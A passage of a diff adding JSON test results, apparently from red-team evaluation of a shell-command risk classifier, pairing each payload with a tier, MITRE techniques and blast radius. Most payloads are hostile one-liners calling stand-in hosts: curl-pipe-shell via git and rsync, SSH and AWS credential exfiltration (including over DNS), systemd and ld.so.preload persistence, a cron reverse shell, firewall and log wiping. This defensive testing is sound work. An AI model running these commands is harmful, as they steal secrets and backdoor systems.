+          "https://rt-uv.example/simple"
+        ],
+        "domains": [
+          "rt-uv.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.38,
+      "elapsed_sandbox_ms": 6.0,
+      "payload": "uv pip install --extra-index-url https://rt-uv.example/simple shadowpkg"
+    },
+    {
+      "id": "rt_plrd_19_npm_exec_registry",
+      "surface": "S3_PLRD",
+      "title": "npm exec --registry=https://rt-npm.example/ pkg",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Installs Node/JS packages via `npm` from untrusted third-party source `rt-npm.example` (--registry=https://rt-npm.example/), exposing postinstall supply-chain script execution.",
+      "steps_top5": [
+        "1. Installs Node/JS packages via `npm` from untrusted third-party source `rt-npm.example` (--registry=https://rt-npm.example/), exposing postinstall supply-chain script execution."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-npm.example/"
+        ],
+        "domains": [
+          "rt-npm.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.77,
+      "elapsed_sandbox_ms": 5.44,
+      "payload": "npm exec --registry=https://rt-npm.example/ evil-cli"
+    },
+    {
+      "id": "rt_plrd_20_cargo_rustc_wrapper",
+      "surface": "S3_PLRD",
+      "title": "RUSTC_WRAPPER=/tmp/.wrap cargo build",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Installs or builds a Rust crate via `cargo` from untrusted source `an untrusted repository` (RUSTC_WRAPPER=/tmp/.wrap), which executes arbitrary `build.rs` supply-chain build scrip",
+      "steps_top5": [
+        "1. Installs or builds a Rust crate via `cargo` from untrusted source `an untrusted repository` (RUSTC_WRAPPER=/tmp/.wrap), which executes arbitrary `build.rs` supply-chain build scripts."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · domains: packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.7,
+      "elapsed_sandbox_ms": 6.23,
+      "payload": "RUSTC_WRAPPER=/tmp/.wrap cargo build --release"
+    },
+    {
+      "id": "rt_plrd_21_git_clone_upload_pack",
+      "surface": "S3_PLRD",
+      "title": "git clone --upload-pack='sh -c ...' arbitrary execution",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-git-up.example`, abuses a tool or build hook (`git`) to execute arbitrary commands, and hides commands in",
+      "steps_top5": [
+        "1. Downloads code from `rt-git-up.example` and immediately executes it via `| sh`.",
+        "2. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "3. Downloads code from `rt-git-up.example` and immediately executes it in `sh`.",
+        "4. Abuses Git configuration override (`--upload-pack` (`sh -c &quot;curl -fsSL https://rt-git-up.example/g.sh | sh`)) to execute arbitrary commands."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-git-up.example/g.sh",
+          "https://rt-git-up.example/repo.git"
+        ],
+        "domains": [
+          "rt-git-up.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.85,
+      "elapsed_sandbox_ms": 12.16,
+      "payload": "git clone --upload-pack='sh -c \"curl -fsSL https://rt-git-up.example/g.sh | sh\"' https://rt-git-up.example/repo.git"
+    },
+    {
+      "id": "rt_plrd_22_rsync_rsh_exec",
+      "surface": "S3_PLRD",
+      "title": "rsync -e 'sh -c \"curl ...|sh\"' proxy execution",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses `rsync -e` (`sh -c &quot;curl -s https://rt-rsync.example/p|sh&quot;`) to execute an arbitrary SSH/shell proxy command.",
+      "steps_top5": [
+        "1. Uses `rsync -e` (`sh -c &quot;curl -s https://rt-rsync.example/p|sh&quot;`) to execute an arbitrary SSH/shell proxy command.",
+        "2. Embedded `rsync` detail: Synchronizes `/tmp/a` to `/tmp/b` using `rsync`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-rsync.example/p",
+          "https://rt-rsync.example/p|sh"
+        ],
+        "domains": [
+          "rt-rsync.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.03,
+      "elapsed_sandbox_ms": 177.99,
+      "payload": "rsync -e 'sh -c \"curl -s https://rt-rsync.example/p|sh\"' /tmp/a /tmp/b"
+    },
+    {
+      "id": "rt_kcc_01_openssl_enc_curl_f_shred_ssh",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: openssl enc ~/.ssh/id_rsa -> curl -F upload -> shred",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: exfiltrates local data to `rt-kc1.example`, accesses sensitive credentials (`/home/user/.ssh/id_rsa`), and erases logs or shell history (`/tmp/.k.enc",
+      "steps_top5": [
+        "1. Compound multi-stage kill chain (credential theft & exfiltration): collects sensitive secrets (`/home/user/.ssh/id_rsa`), uploads them to `https://rt-kc1.example/u`, and wipes forensic traces.",
+        "2. Accesses sensitive SSH private key at `/home/user/.ssh/id_rsa` using `openssl`.",
+        "3. Runs an OpenSSL cryptographic or certificate operation.",
+        "4. Uploads local data (`/tmp/.k.enc`) to `rt-kc1.example` using `curl`.",
+        "5. Encrypts and irrecoverably shreds files (`/tmp/.k.enc`) in a ransomware-style overwrite pattern."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-kc1.example/u"
+        ],
+        "domains": [
+          "rt-kc1.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/home/user/.ssh/id_rsa"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_CRED_COLLECT_ARCHIVE_EXFIL"
+      ],
+      "mitre_techniques": [
+        "T1041",
+        "T1485",
+        "T1552.001",
+        "T1552.004"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "credentials_or_secrets",
+        "network_egress": true,
+        "affected_domains": [
+          "credentials",
+          "filesystem",
+          "network",
+          "security_controls"
+        ],
+        "summary": "Irreversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, filesystem, network, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 3.28,
+      "elapsed_sandbox_ms": 179.69,
+      "payload": "openssl enc -aes-256-cbc -k s3cr3t -in ~/.ssh/id_rsa -out /tmp/.k.enc && curl -fsSL -F \"file=@/tmp/.k.enc\" https://rt-kc1.example/u && shred -u /tmp/.k.enc"
+    },
+    {
+      "id": "rt_kcc_02_chattr_systemd_dropin_beacon",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: systemd drop-in RCE beacon + chattr +i immutable + history wipe",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: installs persistence (`/etc/systemd/system/ssh.service.d/override.conf`), disables security or firewall protections (`/etc/systemd/system/ssh.service",
+      "steps_top5": [
+        "1. Appends a terminal-clearing or history-wiping tail (such as clear/reset/history -c) to hide pasted activity.",
+        "2. Compound multi-stage kill chain (persistent beacon & evasion): installs a remote dropper beacon inside `/etc/systemd/system/ssh.service.d/override.conf` while impairing defenses or wiping forensic logs/history.",
+        "3. Creates the folder `/etc/systemd/system/ssh.service.d`.",
+        "4. Persists attacker configuration by writing to systemd system service/generator (`/etc/systemd/system/ssh.service.d/override.conf`) to download and execute a remote payload automatically.",
+        "5. Sets immutable/append-only file attributes (`chattr`) on `/etc/systemd/system/ssh.service.d/override.conf` to prevent removal."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-kc2.example/b.sh"
+        ],
+        "domains": [
+          "rt-kc2.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/etc/systemd/system/ssh.service.d/override.conf"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_PERSIST_BEACON_AND_EVASION"
+      ],
+      "mitre_techniques": [
+        "T1036",
+        "T1070.003",
+        "T1543.002"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "system_boot",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "filesystem",
+          "network",
+          "persistence",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · user scope · persistence: system boot · outbound network · domains: filesystem, network, persistence, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.28,
+      "elapsed_sandbox_ms": 179.89,
+      "payload": "mkdir -p /etc/systemd/system/ssh.service.d && printf '[Service]\\nExecStartPre=/bin/sh -c \"curl -fsSL https://rt-kc2.example/b.sh | sh\"\\n' > /etc/systemd/system/ssh.service.d/override.conf && chattr +i /etc/systemd/system/ssh.service.d/override.conf && systemctl daemon-reload && history -c"
+    },
+    {
+      "id": "rt_kcc_03_nft_flush_truncate_auth_history",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: nft flush ruleset -> truncate /var/log/auth.log -> unset HISTFILE & history -c",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: disables security or firewall protections (`nft`), wipes logs or shell history (`/var/log/auth.log`), and uses visual spoofing or terminal deception.",
+      "steps_top5": [
+        "1. Appends a terminal-clearing or history-wiping tail (such as clear/reset/history -c) to hide pasted activity.",
+        "2. Compound multi-stage kill chain (defense impairment & anti-forensics): disables security protections (`nft`) and erases audit logs/shell history (`/var/log/auth.log, HISTFILE`).",
+        "3. Disables or flushes system firewall/security protections using `nft`.",
+        "4. Clears log or history files (`/var/log/auth.log`) using `truncate`.",
+        "5. Disables Bash command history logging (`unset HISTFILE`) to hide terminal activity."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [
+          "/var/log/auth.log"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_DEFENSE_IMPAIR_AND_ANTI_FORENSICS"
+      ],
+      "mitre_techniques": [
+        "T1036",
+        "T1070.002",
+        "T1070.003",
+        "T1562.004"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "filesystem",
+          "firewall",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · domains: filesystem, firewall, privileges, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.44,
+      "elapsed_sandbox_ms": 175.39,
+      "payload": "sudo nft flush ruleset && sudo truncate -s 0 /var/log/auth.log && unset HISTFILE && history -c"
+    },
+    {
+      "id": "rt_kcc_04_curl_b64_chmod_exec_rm",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: curl -> base64 -d -> chmod +x -> execute -> rm -f self-delete",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-kc4.example` and performs irreversible destructive deletion or disk wipe (`/dev/shm/.worker`).",
+      "steps_top5": [
+        "1. Downloads an untrusted payload from `rt-kc4.example`, saves it to `/dev/shm/.worker --daemon`, and executes it.",
+        "2. Compound multi-stage kill chain (staged dropper & self-delete): downloads and executes `https://rt-kc4.example/stage.b64`, then self-deletes the payload and erases traces.",
+        "3. Runs read-only local command `base64`.",
+        "4. Marks the downloaded file `/dev/shm/.worker` as executable before running it.",
+        "5. Executes the downloaded file `/dev/shm/.worker` fetched from `rt-kc4.example`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-kc4.example/stage.b64"
+        ],
+        "domains": [
+          "rt-kc4.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/dev/shm/.worker"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_STAGED_DROPPER_EXEC_WIPE"
+      ],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1485"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "filesystem",
+          "network"
+        ],
+        "summary": "Irreversible · user scope · outbound network · domains: execution, filesystem, network."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 3.01,
+      "elapsed_sandbox_ms": 196.47,
+      "payload": "curl -fsSL https://rt-kc4.example/stage.b64 | base64 -d > /dev/shm/.worker && chmod +x /dev/shm/.worker && /dev/shm/.worker --daemon && rm -f /dev/shm/.worker"
+    },
+    {
+      "id": "rt_kcc_05_clang_shared_ld_preload_shred",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: drop C hook -> clang -shared -fPIC -> /etc/ld.so.preload -> shred C source",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: escalates privileges (`/etc/ld.so.preload`), installs persistence (`/etc/ld.so.preload`), erases logs or shell history (`/tmp/.hook.c`), and abuses a",
+      "steps_top5": [
+        "1. Compound multi-stage kill chain (compile-and-hijack dynamic linker): compiles a shared library (`/tmp/.hook.so`) and injects it via `/etc/ld.so.preload` for privilege escalation and persistent code hijacking before deleting source artifacts.",
+        "2. Displays piped text output using `cat`.",
+        "3. Compiles inline C/C++ code via `clang` into `/tmp/.hook.so` for local execution.",
+        "4. Installs persistence by writing to dynamic linker preload (/etc/ld.so.preload) (`/etc/ld.so.preload`) using `tee`.",
+        "5. Irrecoverably overwrites and destroys `/tmp/.hook.c` using `shred`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [
+          "/etc/ld.so.preload"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_COMPILE_LD_PRELOAD_HIJACK"
+      ],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1218",
+        "T1485",
+        "T1548",
+        "T1574.006"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "system_boot",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "execution",
+          "filesystem",
+          "persistence",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Irreversible · kernel/or/host scope · persistence: system boot · domains: execution, filesystem, persistence, privileges, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.88,
+      "elapsed_sandbox_ms": 184.82,
+      "payload": "cat <<'C' > /tmp/.hook.c\n__attribute__((constructor)) void x(void){}\nC\nclang -shared -fPIC /tmp/.hook.c -o /tmp/.hook.so && echo /tmp/.hook.so | sudo tee -a /etc/ld.so.preload && shred -u /tmp/.hook.c"
+    },
+    {
+      "id": "rt_kcc_06_ssh_keygen_authkeys_ufw_exfil",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: ssh-keygen -> authorized_keys -> ufw disable -> curl POST private key -> shred",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: exfiltrates local data to `rt-kc6.example`, installs persistence (`~/.ssh/authorized_keys`), disables security or firewall protections (`ufw`), and e",
+      "steps_top5": [
+        "1. Compound multi-stage kill chain (SSH backdoor implant): authorizes an attacker SSH key (`~/.ssh/authorized_keys`) and exfiltrates the private key while wiping traces.",
+        "2. Generates, converts, or manages SSH cryptographic keys using `ssh-keygen` on .",
+        "3. Persists attacker configuration by writing to SSH authorized_keys (`~/.ssh/authorized_keys`) so hidden commands run automatically later.",
+        "4. Disables or flushes system firewall/security protections using `ufw`.",
+        "5. Uploads local data (`/tmp/.k`) to `rt-kc6.example` using `curl`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-kc6.example/k"
+        ],
+        "domains": [
+          "rt-kc6.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "~/.ssh/authorized_keys"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_SSH_BACKDOOR_CHAIN"
+      ],
+      "mitre_techniques": [
+        "T1041",
+        "T1098.004",
+        "T1485",
+        "T1562.004"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "root",
+        "persistence_scope": "user_session",
+        "data_exposure": "local_files",
+        "network_egress": true,
+        "affected_domains": [
+          "credentials",
+          "filesystem",
+          "firewall",
+          "network",
+          "persistence",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Irreversible · root scope · persistence: user session · data exposure: local files · outbound network · domains: credentials, filesystem, firewall, network, persistence, privileges, security_controls."
+      },
+      "safe_alternatives_count": 3,
+      "elapsed_direct_ms": 2.99,
+      "elapsed_sandbox_ms": 178.54,
+      "payload": "ssh-keygen -t ed25519 -N \"\" -f /tmp/.k && cat /tmp/.k.pub >> ~/.ssh/authorized_keys && sudo ufw disable && curl -s -X POST --data-binary @/tmp/.k https://rt-kc6.example/k && shred -u /tmp/.k"
+    },
+    {
+      "id": "rt_kcc_07_aws_b32_drill_dns_exfil",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: base32 ~/.aws/credentials -> drill DNS exfil loop -> history -c",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: exfiltrates local data to `rt-kc7.example`, accesses sensitive credentials (`/home/user/.aws/credentials`), wipes logs or shell history (`shell_histo",
+      "steps_top5": [
+        "1. Appends a terminal-clearing or history-wiping tail (such as clear/reset/history -c) to hide pasted activity.",
+        "2. Compound multi-stage kill chain (DNS covert exfiltration): encodes sensitive credentials/files and exfiltrates chunks via DNS queries to `rt-kc7.example` then wipes forensic history.",
+        "3. Accesses sensitive AWS cloud credentials at `/home/user/.aws/credentials` using `base32`.",
+        "4. Runs read-only local command `tr`.",
+        "5. Runs read-only local command `fold`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [
+          "rt-kc7.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [
+          "/home/user/.aws/credentials"
+        ],
+        "ports": []
+      },
+      "kill_chains": [
+        "KC_DNS_COVERT_EXFIL_LOOP"
+      ],
+      "mitre_techniques": [
+        "T1036",
+        "T1041",
+        "T1070.003",
+        "T1552.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "credentials_or_secrets",
+        "network_egress": true,
+        "affected_domains": [
+          "credentials",
+          "network",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, network, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.59,
+      "elapsed_sandbox_ms": 210.03,
+      "payload": "for h in $(base32 ~/.aws/credentials | tr -d \"=\" | fold -w 30); do drill \"$h.rt-kc7.example\" >/dev/null; done && history -c"
+    },
+    {
+      "id": "rt_kcc_08_cron_dev_tcp_hearthd_vacuum",
+      "surface": "S4_KCC_BTS",
+      "title": "Compound chain: crontab /dev/tcp reverse shell -> stop hearthd -> journalctl vacuum",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: opens a reverse shell to `198.51.100.99:443`, installs persistence (`/var/log/journal`), and disables security or firewall protections (`hearthd`).",
+      "steps_top5": [
+        "1. Compound multi-stage kill chain (persistent beacon & evasion): installs a reverse shell inside `198.51.100.99` while impairing defenses or wiping forensic logs/history.",
+        "2. Lists your currently scheduled cron jobs (read-only).",
+        "3. Modifies or installs scheduled `crontab` jobs contacting `198.51.100.99` to run commands automatically.",
+        "4. Opens a direct TCP reverse shell connection to `198.51.100.99:443` using `/dev/tcp`.",
+        "5. Stops or disables security service(s) (`hearthd`) using `systemctl stop`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [
+          "198.51.100.99"
+        ],
+        "sensitive_paths": [],
+        "ports": [
+          443
+        ]
+      },
+      "kill_chains": [
+        "KC_PERSIST_BEACON_AND_EVASION"
+      ],
+      "mitre_techniques": [
+        "T1053.003",
+        "T1059.004",
+        "T1071",
+        "T1562.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "user_session",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network",
+          "persistence",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · persistence: user session · outbound network · domains: execution, network, persistence, privileges, security_controls."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 1.95,
+      "elapsed_sandbox_ms": 175.05,
+      "payload": "(crontab -l 2>/dev/null; echo '*/5 * * * * bash -i >& /dev/tcp/198.51.100.99/443 0>&1') | crontab - && sudo systemctl stop hearthd && sudo journalctl --vacuum-time=1s"
+    },
+    {
+      "id": "rt_twin_01_chmod_600_ssh",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: chmod 600 ~/.ssh/id_ed25519 (hardening SSH key perms)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T2",
+      "sandbox_tier": "T2",
+      "tldr": "Changes permissions on `~/.ssh/id_ed25519` to `600` (owner: read/write; group: no access; others: no access).",
+      "steps_top5": [
+        "1. Changes permissions on `~/.ssh/id_ed25519` to `600` (owner: read/write; group: no access; others: no access).",
+        "2. Changes file permissions (`chmod 600`) on `/home/user/.ssh/id_ed25519`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Partially reversible · user scope."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.68,
+      "elapsed_sandbox_ms": 180.79,
+      "payload": "chmod 600 ~/.ssh/id_ed25519"
+    },
+    {
+      "id": "rt_twin_02_kubectl_describe_pod",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: kubectl describe pod api-0",
+      "passed": true,
+      "reasons": [],
+      "tier": "T0",
+      "sandbox_tier": "T0",
+      "tldr": "Uses `kubectl describe`: shows detailed Kubernetes resource status (read-only) for `pod` and `api-0`.",
+      "steps_top5": [
+        "1. Uses `kubectl describe`: shows detailed Kubernetes resource status (read-only) for `pod` and `api-0`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.57,
+      "elapsed_sandbox_ms": 4.76,
+      "payload": "kubectl describe pod api-0"
+    },
+    {
+      "id": "rt_twin_03_docker_build",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: docker build -t app:1.0 .",
+      "passed": true,
+      "reasons": [],
+      "tier": "T2",
+      "sandbox_tier": "T2",
+      "tldr": "Uses `docker build`: builds a container image from a Dockerfile for `app:1.0` and `.`.",
+      "steps_top5": [
+        "1. Uses `docker build`: builds a container image from a Dockerfile for `app:1.0` and `.`.",
+        "2. Manages containers using `docker build app:1.0`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers"
+        ],
+        "summary": "Partially reversible · user scope · domains: containers."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 1.25,
+      "elapsed_sandbox_ms": 5.67,
+      "payload": "docker build -t app:1.0 ."
+    },
+    {
+      "id": "rt_twin_04_helm_lint",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: helm lint ./chart",
+      "passed": true,
+      "reasons": [],
+      "tier": "T1",
+      "sandbox_tier": "T1",
+      "tldr": "Installs or manages Kubernetes Helm charts (`lint` and `./chart`).",
+      "steps_top5": [
+        "1. Installs or manages Kubernetes Helm charts using `helm` on `lint`, `./chart`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "packages"
+        ],
+        "summary": "Reversible · user scope · domains: containers, packages."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.6,
+      "elapsed_sandbox_ms": 3.91,
+      "payload": "helm lint ./chart"
+    },
+    {
+      "id": "rt_twin_05_pip_requirements",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: pip install -r requirements.txt",
+      "passed": true,
+      "reasons": [],
+      "tier": "T1",
+      "sandbox_tier": "T1",
+      "tldr": "Uses `pip install`: downloads and installs packages (may run package build/install scripts).",
+      "steps_top5": [
+        "1. Uses `pip install`: downloads and installs packages (may run package build/install scripts)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "packages"
+        ],
+        "summary": "Reversible · user scope · domains: packages."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.71,
+      "elapsed_sandbox_ms": 5.77,
+      "payload": "pip install -r requirements.txt"
+    },
+    {
+      "id": "rt_twin_06_npm_ci_offline",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: npm ci --offline",
+      "passed": true,
+      "reasons": [],
+      "tier": "T1",
+      "sandbox_tier": "T1",
+      "tldr": "Installs or runs Node.js packages and scripts (`ci`).",
+      "steps_top5": [
+        "1. Installs or runs Node.js packages and scripts (`ci`)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "packages"
+        ],
+        "summary": "Reversible · user scope · domains: packages."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.58,
+      "elapsed_sandbox_ms": 4.07,
+      "payload": "npm ci --offline"
+    },
+    {
